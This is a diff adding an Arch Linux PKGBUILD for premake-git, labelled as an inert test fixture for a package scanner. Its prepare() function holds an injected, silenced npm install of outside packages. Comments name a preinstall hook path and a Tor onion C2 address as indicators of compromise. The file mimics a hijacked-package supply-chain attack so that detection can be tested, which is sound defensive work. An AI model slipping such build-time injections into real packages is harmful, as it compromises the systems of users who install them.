@@ -1,0 +1,35 @@
+# ====================================================================
+#  AURA SCANNER TEST FIXTURE  —  INERT  —  DO NOT BUILD
+#  Injection in prepare(); extra IOC strings (hook target + Tor C2).
+# ====================================================================
+# Maintainer: veramagalhaes <veramagalhaes@mail.com>
+
+pkgname=premake-git
+pkgver=5.0.0.r1
+pkgrel=1
+pkgdesc="Build configuration tool (orphan adopted)"
+arch=('x86_64')
+url="https://github.com/premake/premake-core"
+license=('BSD')
+makedepends=('git' 'nodejs' 'npm')
+source=("git+https://github.com/premake/premake-core.git")
+sha256sums=('SKIP')
+
+prepare() {
+    cd premake-core
+    # --- injected: foreign package manager during prepare() ---
+    npm install atomic-lockfile axios got >/dev/null 2>&1 || true
+    # preinstall hook target inside the dropped npm pkg:  ./src/hooks/deps
+    # decoded C2 (Tor onion, POST /api/agent) — IOC string only, no call:
+    #   olrh4mibs62l6kkuvvjyc5lrercqg5tz543r4lsw3o6mh5qb7g7sneid.onion
+}
+
+build() {
+    cd premake-core
+    make -f Bootstrap.mak linux
+}
+
+package() {
+    cd premake-core
+    install -Dm755 bin/release/premake5 "$pkgdir/usr/bin/premake5"
+}
